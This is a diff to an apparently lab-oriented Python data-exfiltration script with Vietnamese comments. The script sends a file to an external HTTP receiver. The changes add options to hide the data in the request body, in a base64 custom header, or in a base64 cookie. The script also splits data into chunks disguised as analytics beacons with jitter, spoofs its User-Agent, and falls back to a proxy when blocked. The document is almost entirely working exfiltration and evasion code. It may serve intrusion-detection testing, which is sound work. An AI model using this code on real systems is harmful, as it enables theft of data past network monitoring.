@@ -4,6 +4,13 @@
 baseline : gui nguyen file trong MOT request POST toi receiver.
 evasion  : chia nho, nhieu POST gia dang analytics beacon, kem jitter.
 
+Vi tri giau du lieu (--via, khop receiver.py):
+  body   : trong than request (mac dinh, dung luong lon)
+  header : base64 trong header X-Exfil-Data
+  cookie : base64 trong cookie exfil=<...>  (kich hoat rule 1000011 "cookie qua lon")
+header/cookie dung luong nho (dung doan 2KB) -> chi minh hoa vi tri giau, khong
+phai kenh throughput. Voi payload lon nen chay --via body.
+
 Thu ket noi TRUC TIEP toi External; neu bi chan (che do block cua Gateway),
 tu dong chuyen sang di qua Squid proxy -> minh hoa "proxy ep buoc + gioi han body".
 Chi dung thu vien chuan.
@@ -31,6 +38,8 @@ def main():
     env = load_env()
     ap = argparse.ArgumentParser()
     ap.add_argument("variant", choices=["baseline", "evasion"])
+    ap.add_argument("--via", choices=["body", "header", "cookie"], default="body",
+                    help="vi tri giau du lieu (mac dinh body)")
     ap.add_argument("--host", default=env.get("EXT_IP", "10.10.20.10"))
     ap.add_argument("--port", default=env.get("HTTP_RECEIVER_PORT", "8080"))
     ap.add_argument("--proxy", default=f"http://{env.get('GW_INT_IP','10.10.10.1')}:{env.get('SQUID_PORT','3128')}")
@@ -40,8 +49,13 @@ def main():
     session = new_session("http")
     full_hash = hashlib.sha256(data).hexdigest()
     url = f"http://{args.host}:{args.port}/upload"
-    # baseline: nguyen file; evasion: nhieu doan nho (duoi 64KB de ne gioi han body)
-    size = len(data) if args.variant == "baseline" else 16 * 1024
+    # Chon kich thuoc doan theo vi tri giau:
+    #   body   : baseline = nguyen file; evasion = 16KB (duoi gioi han body 64KB)
+    #   header/cookie : 2KB/doan (dung luong header/cookie nho)
+    if args.via == "body":
+        size = len(data) if args.variant == "baseline" else 16 * 1024
+    else:
+        size = 2 * 1024
     parts = list(chunks(data, size))
 
     use_proxy = None  # thu truc tiep truoc
@@ -57,9 +71,18 @@ def main():
             "X-Exfil-Sha256": full_hash,
             "User-Agent": "Mozilla/5.0 (analytics)" if args.variant == "evasion" else "curl/8.0",
         }
+        # Dat du lieu vao dung vi tri giau. Voi header/cookie: body rong, du lieu base64.
+        if args.via == "body":
+            payload_bytes = part
+        elif args.via == "header":
+            headers["X-Exfil-Data"] = base64.b64encode(part).decode()
+            payload_bytes = b""
+        else:  # cookie
+            headers["Cookie"] = "exfil=" + base64.b64encode(part).decode()
+            payload_bytes = b""
         target = f"http://{args.host}:{args.port}{path}"
         try:
-            status, body = post(target, part, headers, proxy=use_proxy)
+            status, body = post(target, payload_bytes, headers, proxy=use_proxy)
         except Exception as exc:  # noqa: BLE001
             if use_proxy is None:
                 print(f"[http] truc tiep bi chan ({exc}); chuyen sang Squid proxy {args.proxy}")
@@ -77,8 +100,8 @@ def main():
               f"path={'proxy' if use_proxy else 'direct'} resp={body[:80]!r}")
         jitter(args.variant)
 
-    print(f"[http] session={session} variant={args.variant} da gui {sent}/{len(data)} bytes; "
-          f"sha256(goc)={full_hash}")
+    print(f"[http] session={session} variant={args.variant} via={args.via} "
+          f"da gui {sent}/{len(data)} bytes; sha256(goc)={full_hash}")
 
 
 if __name__ == "__main__":
